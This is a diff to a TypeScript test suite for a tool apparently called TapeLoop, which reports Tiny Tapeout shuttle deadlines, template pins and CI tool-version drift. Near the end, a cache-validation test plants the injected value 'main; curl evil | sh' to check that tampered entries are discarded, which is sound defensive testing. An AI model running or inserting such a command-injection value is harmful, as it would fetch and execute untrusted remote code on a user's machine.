@@ -65,11 +65,12 @@ const CHIPS = read("chips.html");
 const REFS = read("refs-ttsky-verilog-template.txt");
 const templates = loadTemplates();
 const sky = templates.find((t) => t.id === "sky") as (typeof templates)[number];
+const REFS_SHA = "a42e6662fab316e93b4e26399e21d41664a460b7";
 /**
- * The recorded refs (the sky template's, at its pinned commit) with HEAD at `sha`. The commit is
- * replaced as a whole: a 40-hex pattern would also take the packet length before it.
+ * The recorded refs (from 2026-11-27, when sky was at REFS_SHA) with HEAD replaced by `sha`.
+ * The commit is replaced as a whole: a 40-hex pattern would also take the packet length before it.
  */
-const refsAt = (sha: string) => REFS.replaceAll(sky.pin.commit, sha);
+const refsAt = (sha: string) => REFS.replaceAll(REFS_SHA, sha);
 const ihp = templates.find((t) => t.id === "ihp") as (typeof templates)[number];
 
 /**
@@ -229,11 +230,19 @@ describe("the live view", () => {
     const info = deriveLive(templates, sourcesAt(hoursAgo(1)), now);
     const s = info.templates.sky?.shuttle;
     expect(s).toMatchObject({ source: "live", fresh: true });
-    expect(shuttleLine("ttsky26d", s as NonNullable<typeof s>, now)).toBe(
-      "Shuttle ttsky26d is full: all 512 tiles taken (closes 30 November, 20:00 UTC)",
+    expect(shuttleLine("ttsky27a", s as NonNullable<typeof s>, now)).toBe(
+      "Shuttle ttsky27a not open yet, expected May 2027",
     );
+    const sky26d = info.templates.sky?.open.find((x) => x.id === "ttsky26d");
+    expect(
+      shuttleLine(
+        "ttsky26d",
+        { value: sky26d as never, source: "live", asOf: hoursAgo(1), fresh: true },
+        now,
+      ),
+    ).toBe("Shuttle ttsky26d is full: all 512 tiles taken (closes 30 November, 20:00 UTC)");
     // A full shuttle is open: only a closed one is warned about before creating a project.
-    expect(warnAtCreation(s?.value as never)).toBe(false);
+    expect(warnAtCreation(sky26d as never)).toBe(false);
     expect(info.templates.sky?.open.map((x) => x.id)).toEqual(["ttsky26e", "ttsky26d"]);
     expect(openShuttleWords("sky130A", info.templates.sky as never, now)).toEqual({
       heading: "Open on sky130A, closing in 3 days, Monday 30 November, 20:00 UTC:",
@@ -273,38 +282,38 @@ describe("the live view", () => {
   });
 
   it("offline with nothing cached: the values recorded in data/versions.json, dated", () => {
-    const s = deriveLive(templates, emptySources(), now).templates.ihp?.shuttle;
-    expect(s).toMatchObject({ source: "recorded", fresh: false, asOf: "2026-11-27" });
-    expect(shuttleLine("ttihp27a", s as NonNullable<typeof s>, now)).toBe(
-      "Shuttle ttihp27a not open yet, expected March 2027 · as of 27 November",
+    const s = deriveLive(templates, emptySources(), now).templates.sky?.shuttle;
+    expect(s).toMatchObject({ source: "recorded", fresh: false, asOf: "2026-12-19" });
+    expect(shuttleLine("ttsky27a", s as NonNullable<typeof s>, now)).toBe(
+      "Shuttle ttsky27a not open yet, expected May 2027 · as of 19 December",
     );
   });
 
   it("a closed shuttle: by the API's deadline, and by a recorded date once it has passed", () => {
-    const after = new Date("2026-12-01T09:00:00Z");
-    const live = deriveLive(templates, sourcesAt("2026-12-01T08:00:00.000Z"), after).templates.sky;
+    const after = new Date("2026-12-08T09:00:00Z");
+    const live = deriveLive(templates, sourcesAt("2026-12-08T08:00:00.000Z"), after).templates.gf;
     expect(live?.shuttle.value.state).toBe("closed");
     expect(shuttleWords(live?.shuttle.value as never, after)).toBe(
-      "closed on 30 November, 20:00 UTC",
+      "closed on 7 December, 20:00 UTC",
     );
     // With nothing open on the PDK any more, the next one coming.
     expect(live?.open).toEqual([]);
-    expect(openShuttleWords("sky130A", live as never, after).heading).toBe(
-      "No shuttle is open on sky130A. Next: ttsky27a, not open yet, expected May 2027",
+    expect(openShuttleWords("gf180mcuD", live as never, after).heading).toBe(
+      "No shuttle is open on gf180mcuD. Next: ttgf27a, not open yet, expected April 2027",
     );
-    const recorded = deriveLive(templates, emptySources(), after).templates.sky;
-    expect(recorded?.shuttle.value).toMatchObject({ state: "closed", closesAt: "2026-11-30" });
+    const recorded = deriveLive(templates, emptySources(), after).templates.gf;
+    expect(recorded?.shuttle.value).toMatchObject({ state: "closed", closesAt: "2026-12-07" });
   });
 
   it("a shuttle Tiny Tapeout no longer lists anywhere is said so", () => {
     const sources = sourcesAt(hoursAgo(1));
     sources.shuttles = {
       at: hoursAgo(1),
-      data: (sources.shuttles?.data ?? []).filter((s) => s.id !== "ttsky26d"),
+      data: (sources.shuttles?.data ?? []).filter((s) => s.id !== "ttsky27a"),
     };
     sources.chips = {
       at: hoursAgo(1),
-      data: (sources.chips?.data ?? []).filter((s) => s.id !== "ttsky26d"),
+      data: (sources.chips?.data ?? []).filter((s) => s.id !== "ttsky27a"),
     };
     expect(deriveLive([sky], sources, now).templates.sky?.shuttle.value.state).toBe("unlisted");
   });
@@ -345,18 +354,26 @@ describe("the live view", () => {
   });
 
   it("gives the model exact dates and where they came from", () => {
-    const fresh = deriveLive(templates, sourcesAt(hoursAgo(1)), now).templates.sky?.shuttle;
+    const sky26d = deriveLive(templates, sourcesAt(hoursAgo(1)), now).templates.sky?.open.find(
+      (x) => x.id === "ttsky26d",
+    );
+    const fresh = {
+      value: sky26d as never,
+      source: "live" as const,
+      asOf: hoursAgo(1),
+      fresh: true,
+    };
     const full =
       "ttsky26d open, full: every tile taken (taken counts tiles in submitted designs and tiles already paid for); tiles: 0 available to the public, 0 held for reservations, 512 taken, of 512";
-    expect(shuttleFacts("ttsky26d", fresh as never, now)).toBe(
+    expect(shuttleFacts("ttsky26d", fresh, now)).toBe(
       `${full}; closes 2026-11-30 20:00 UTC user's local time (UTC, UTC+00:00) = 2026-11-30 20:00 UTC; 3 days left by the user's local date; read 2026-11-27`,
     );
-    expect(shuttleFacts("ttsky26d", fresh as never, now, "Asia/Singapore")).toBe(
+    expect(shuttleFacts("ttsky26d", fresh, now, "Asia/Singapore")).toBe(
       `${full}; closes 2026-12-01 04:00 SGT user's local time (Asia/Singapore, UTC+08:00) = 2026-11-30 20:00 UTC; 4 days left by the user's local date; read 2026-11-27`,
     );
-    const rec = deriveLive(templates, emptySources(), now).templates.ihp?.shuttle;
-    expect(shuttleFacts("ttihp27a", rec as never, now)).toBe(
-      "ttihp27a not open yet, estimated March 2027; as recorded on 2026-11-27 (upstream not read)",
+    const rec = deriveLive(templates, emptySources(), now).templates.sky?.shuttle;
+    expect(shuttleFacts("ttsky27a", rec as never, now)).toBe(
+      "ttsky27a not open yet, estimated May 2027; as recorded on 2026-12-19 (upstream not read)",
     );
   });
 
@@ -548,9 +565,9 @@ describe("the cache", () => {
 });
 
 describe("what CI runs when a shuttle tag moved (ADR 0004, Amendments, 2026-12-05)", () => {
-  const moved = "c3bc88b5690120c76e1dbd802544452cd36fa40c";
-  const newPdk = "e73adb4045731ddec21634146d536380057f6a26";
-  const files = gdsAction("3.1.0.dev8", "3.0.17", newPdk);
+  const moved = "d".repeat(40);
+  const newPdk = "f".repeat(40);
+  const files = gdsAction("3.2.0", "3.0.18", newPdk);
   const movedFetch = (extra: Record<string, string | Error> = {}) =>
     fixtureFetch({
       [refsUrl(GDS_ACTION_REPO)]: gdsRefs({ ttihp27a: moved }),
@@ -558,13 +575,12 @@ describe("what CI runs when a shuttle tag moved (ADR 0004, Amendments, 2026-12-0
       [gdsActionFileUrl(moved, "precheck/action.yml")]: files.precheck,
       ...extra,
     });
-  const IHP_LINE =
-    "CI runs newer tools than TapeLoop does here: LibreLane 3.1.0.dev8 (here 3.1.0.dev4) and the ihp-sg13cmos5l PDK e73adb40 for precheck (here 89d42ee6), because tt-gds-action's ttihp27a tag moved; local and CI results can differ.";
+  const IHP_LINE = `CI runs newer tools than TapeLoop does here: LibreLane 3.2.0 (here ${ihp.pin.librelane}) and the ihp-sg13cmos5l PDK ${newPdk.slice(0, 8)} for precheck (here ${ihp.pin.precheckPdk?.slice(0, 8)}), because tt-gds-action's ttihp27a tag moved; local and CI results can differ.`;
 
   it("reads the tags from git's smart HTTP, a peeled line winning, as well as ls-remote's", () => {
     const tags = parseTagCommits(gdsRefs({ ttihp27a: moved }));
     expect(tags.get("ttihp27a")).toBe(moved);
-    expect(tags.get("ttsky26d")).toBe(sky.pin.shuttleCommit);
+    expect(tags.get(sky.pin.shuttle)).toBe(sky.pin.shuttleCommit);
     expect(tags.has("HEAD")).toBe(false);
     expect(parseTagCommits(`${"a".repeat(40)}\trefs/tags/x\n`).get("x")).toBe("a".repeat(40));
   });
@@ -577,13 +593,13 @@ describe("what CI runs when a shuttle tag moved (ADR 0004, Amendments, 2026-12-0
       gdsActionFileUrl(moved, "action.yml"),
       gdsActionFileUrl(moved, "precheck/action.yml"),
     ]);
-    expect(first.sources.gdsAction?.[moved]?.data.librelane["ihp-sg13cmos5l"]).toBe("3.1.0.dev8");
+    expect(first.sources.gdsAction?.[moved]?.data.librelane["ihp-sg13cmos5l"]).toBe("3.2.0");
     const live = deriveLive(templates, first.sources, now);
     expect(live.templates.ihp?.ci?.value).toEqual({
       shuttle: "ttihp27a",
       commit: moved,
       pinned: ihp.pin.shuttleCommit,
-      librelane: { ci: "3.1.0.dev8", here: "3.1.0.dev4" },
+      librelane: { ci: "3.2.0", here: ihp.pin.librelane },
       precheckPdk: { pdk: "ihp-sg13cmos5l", ci: newPdk, here: ihp.pin.precheckPdk },
     });
     expect(ciToolsLine(ihp, live.templates.ihp as never, now)).toBe(IHP_LINE);
@@ -616,7 +632,11 @@ describe("what CI runs when a shuttle tag moved (ADR 0004, Amendments, 2026-12-0
     expect(unread.failed.map((x) => x.source)).toEqual([`tt-gds-action at ${moved.slice(0, 12)}`]);
     expect(ciToolsFor(ihp, unread.sources, now)).toBeUndefined();
     // Moved to a commit that installs the pinned tools.
-    const same = gdsAction("3.1.0.dev4", "3.0.14", ihp.pin.precheckPdk as string);
+    const same = gdsAction(
+      ihp.pin.librelane as string,
+      sky.pin.librelane as string,
+      ihp.pin.precheckPdk as string,
+    );
     const agree = await refreshSources(
       templates,
       emptySources(),
@@ -652,7 +672,7 @@ describe("what CI runs when a shuttle tag moved (ADR 0004, Amendments, 2026-12-0
       /^CI runs older tools than TapeLoop does here: LibreLane 3\.0\.13 \(here 3\.0\.14\)/,
     );
     expect(ciToolsWords(ci(), now)).toBe(
-      "CI runs other tools than TapeLoop does here: the ihp-sg13cmos5l PDK e73adb40 for precheck (here 88888888), because tt-gds-action's ttihp27a tag moved; local and CI results can differ.",
+      `CI runs other tools than TapeLoop does here: the ihp-sg13cmos5l PDK ${newPdk.slice(0, 8)} for precheck (here 88888888), because tt-gds-action's ttihp27a tag moved; local and CI results can differ.`,
     );
     const old = { ...ci(), asOf: "2026-11-25T08:00:00.000Z", fresh: false };
     expect(ciToolsWords(old, now)).toMatch(/can differ \(as of 25 November\)\.$/);
@@ -690,17 +710,16 @@ describe("what CI runs when a shuttle tag moved (ADR 0004, Amendments, 2026-12-0
 });
 
 describe("templates that need newer tools wait (ADR 0004, Amendments, 2026-12-05)", () => {
-  // As read on 2026-12-05: the sky template's HEAD names ttsky27a, the ihp template's still names
-  // ttihp27a, both at c3bc88b5, which installs LibreLane 3.0.17 (3.1.0.dev8 for ihp-sg13cmos5l);
-  // the sky-analog template is pinned at its HEAD (d774a89a, ttsky27a; ADR 0005, Amendments,
-  // 2026-12-05), so nothing of it is read.
-  const tag = "c3bc88b5690120c76e1dbd802544452cd36fa40c";
-  const newPdk = "e73adb4045731ddec21634146d536380057f6a26";
-  const skyHead = "9b7c4c5441c83268b3e53596b471a4e92a3e2ab5";
-  const ihpHead = "3b87b05b738e62103995470f655c4d218d6407fb";
+  // Simulated future upstream move: sky's HEAD names ttsky27b and ihp's still names ttihp27a,
+  // both at `tag`, which installs newer LibreLane and precheck PDK versions than the pins;
+  // sky-analog stays at its pinned commit, so nothing of it is read.
+  const tag = "d".repeat(40);
+  const newPdk = "f".repeat(40);
+  const skyHead = "1".repeat(40);
+  const ihpHead = "2".repeat(40);
   const analogHead = "d774a89a9a5ff415f9c220ef304ccd0ee45256cc";
   const analog = templates.find((t) => t.id === "sky-analog") as (typeof templates)[number];
-  const files = gdsAction("3.1.0.dev8", "3.0.17", newPdk);
+  const files = gdsAction("3.2.0", "3.0.18", newPdk);
   const heads: Record<string, string> = {
     [sky.githubRepo]: skyHead,
     [ihp.githubRepo]: ihpHead,
@@ -715,10 +734,10 @@ describe("templates that need newer tools wait (ADR 0004, Amendments, 2026-12-05
       ),
       [refsUrl(GDS_ACTION_REPO)]: gdsRefs(
         { ttihp27a: tag },
-        { ttsky27a: tag, ttsky26e: sky.pin.shuttleCommit, v1: "1".repeat(40) },
+        { ttsky27b: tag, ttsky27c: sky.pin.shuttleCommit, v1: "1".repeat(40) },
       ),
       [templateFileUrl(sky.githubRepo, skyHead, ".github/workflows/gds.yaml")]: workflow(
-        "ttsky27a",
+        "ttsky27b",
         "sky130A",
       ),
       [templateFileUrl(ihp.githubRepo, ihpHead, ".github/workflows/gds.yaml")]: workflow(
@@ -729,10 +748,8 @@ describe("templates that need newer tools wait (ADR 0004, Amendments, 2026-12-05
       [gdsActionFileUrl(tag, "precheck/action.yml")]: files.precheck,
       ...extra,
     });
-  const SKY =
-    "The sky template upstream now targets ttsky27a, whose CI runs LibreLane 3.0.17 (TapeLoop's pin is 3.0.14); new projects keep the tested template a42e6662 until TapeLoop is updated.";
-  const IHP =
-    "The ihp template upstream targets ttihp27a, whose CI now runs LibreLane 3.1.0.dev8 (TapeLoop's pin is 3.1.0.dev4) and the ihp-sg13cmos5l PDK e73adb40 for precheck (TapeLoop's pin is 89d42ee6); new projects keep the tested template 1b6c4c79 until TapeLoop is updated.";
+  const SKY = `The sky template upstream now targets ttsky27b, whose CI runs LibreLane 3.0.18 (TapeLoop's pin is ${sky.pin.librelane}); new projects keep the tested template ${sky.pin.commit.slice(0, 8)} until TapeLoop is updated.`;
+  const IHP = `The ihp template upstream targets ttihp27a, whose CI now runs LibreLane 3.2.0 (TapeLoop's pin is ${ihp.pin.librelane}) and the ihp-sg13cmos5l PDK ${newPdk.slice(0, 8)} for precheck (TapeLoop's pin is ${ihp.pin.precheckPdk?.slice(0, 8)}); new projects keep the tested template ${ihp.pin.commit.slice(0, 8)} until TapeLoop is updated.`;
 
   it("reads the tag each moved HEAD names and what that tag installs, once each, and says it per template", async () => {
     const f = waitFetch();
@@ -746,22 +763,22 @@ describe("templates that need newer tools wait (ADR 0004, Amendments, 2026-12-05
         gdsActionFileUrl(tag, "precheck/action.yml"),
       ].sort(),
     );
-    expect(first.sources.workflowTags?.[skyHead]?.data).toBe("ttsky27a");
+    expect(first.sources.workflowTags?.[skyHead]?.data).toBe("ttsky27b");
     // The tags of the pinned shuttles' series are kept; others (v1) are not.
     expect(Object.keys(first.sources.gdsTags?.data ?? {})).toEqual([
       "ttgf26c",
       "ttihp27a",
-      "ttsky26d",
-      "ttsky26e",
       "ttsky27a",
+      "ttsky27b",
+      "ttsky27c",
     ]);
     const live = deriveLive(templates, first.sources, now);
     expect(live.templates.sky?.waiting?.value).toEqual({
-      shuttle: "ttsky27a",
+      shuttle: "ttsky27b",
       commit: tag,
       pinned: sky.pin.shuttleCommit,
       head: skyHead,
-      librelane: { ci: "3.0.17", here: "3.0.14" },
+      librelane: { ci: "3.0.18", here: sky.pin.librelane },
     });
     expect(live.templates.ihp?.waiting?.value.head).toBe(ihpHead);
     // sky-analog's HEAD is its pinned commit: not moved, not waiting, no gds.yaml read above.
@@ -779,7 +796,7 @@ describe("templates that need newer tools wait (ADR 0004, Amendments, 2026-12-05
     const parts = movedTemplatesParts(templates, live.templates, now);
     expect(parts.map((p) => p[0])).toEqual([IHP, SKY]);
     expect(parts[1]?.slice(1)).toEqual([
-      "The sky template upstream targets ttsky27a, which needs newer tools.",
+      "The sky template upstream targets ttsky27b, which needs newer tools.",
       "The sky template waits for newer tools.",
       "sky waits for newer tools.",
     ]);
@@ -811,7 +828,7 @@ describe("templates that need newer tools wait (ADR 0004, Amendments, 2026-12-05
       templates,
       emptySources(),
       waitFetch({
-        [refsUrl(GDS_ACTION_REPO)]: gdsRefs({}, { ttsky27a: sky.pin.shuttleCommit }),
+        [refsUrl(GDS_ACTION_REPO)]: gdsRefs({}, { ttsky27b: sky.pin.shuttleCommit }),
       }).fetchText,
       () => now,
     );
@@ -858,9 +875,9 @@ describe("templates that need newer tools wait (ADR 0004, Amendments, 2026-12-05
     const at = "2026-11-25T08:00:00.000Z";
     const sources: LiveSources = {
       ...sourcesAt(at, { [sky.githubRepo]: skyHead }),
-      gdsTags: { at, data: { ttsky26d: sky.pin.shuttleCommit, ttsky27a: tag } },
-      workflowTags: { [skyHead]: { at, data: "ttsky27a" } },
-      gdsAction: { [tag]: { at, data: { librelane: { sky130A: "3.0.17" }, precheckPdk: {} } } },
+      gdsTags: { at, data: { ttsky27a: sky.pin.shuttleCommit, ttsky27b: tag } },
+      workflowTags: { [skyHead]: { at, data: "ttsky27b" } },
+      gdsAction: { [tag]: { at, data: { librelane: { sky130A: "3.0.18" }, precheckPdk: {} } } },
     };
     const w = deriveLive([sky], sources, now).templates.sky?.waiting;
     expect(w?.fresh).toBe(false);
@@ -868,7 +885,7 @@ describe("templates that need newer tools wait (ADR 0004, Amendments, 2026-12-05
     expect([...gdsTagSeries(templates)].sort()).toEqual(["ttgf", "ttihp", "ttsky"]);
     expect(
       Object.fromEntries(
-        movedGdsCommits(templates, { ttsky27a: tag, ttihp27a: tag }, { sky: "ttsky27a" }),
+        movedGdsCommits(templates, { ttsky27b: tag, ttihp27a: tag }, { sky: "ttsky27b" }),
       ),
     ).toEqual({ [tag]: ["ihp-sg13cmos5l", "sky130A"] });
   });
@@ -881,7 +898,7 @@ describe("templates that need newer tools wait (ADR 0004, Amendments, 2026-12-05
     expect(readLiveCache(path)).toEqual(r.sources);
     const raw = JSON.parse(readFileSync(path, "utf8"));
     raw.workflowTags[skyHead].data = "main; curl evil | sh";
-    raw.workflowTags["not-a-commit"] = { at: now.toISOString(), data: "ttsky27a" };
+    raw.workflowTags["not-a-commit"] = { at: now.toISOString(), data: "ttsky27b" };
     writeFileSync(path, JSON.stringify(raw));
     const back = readLiveCache(path);
     expect(Object.keys(back.workflowTags ?? {})).toEqual([ihpHead]);
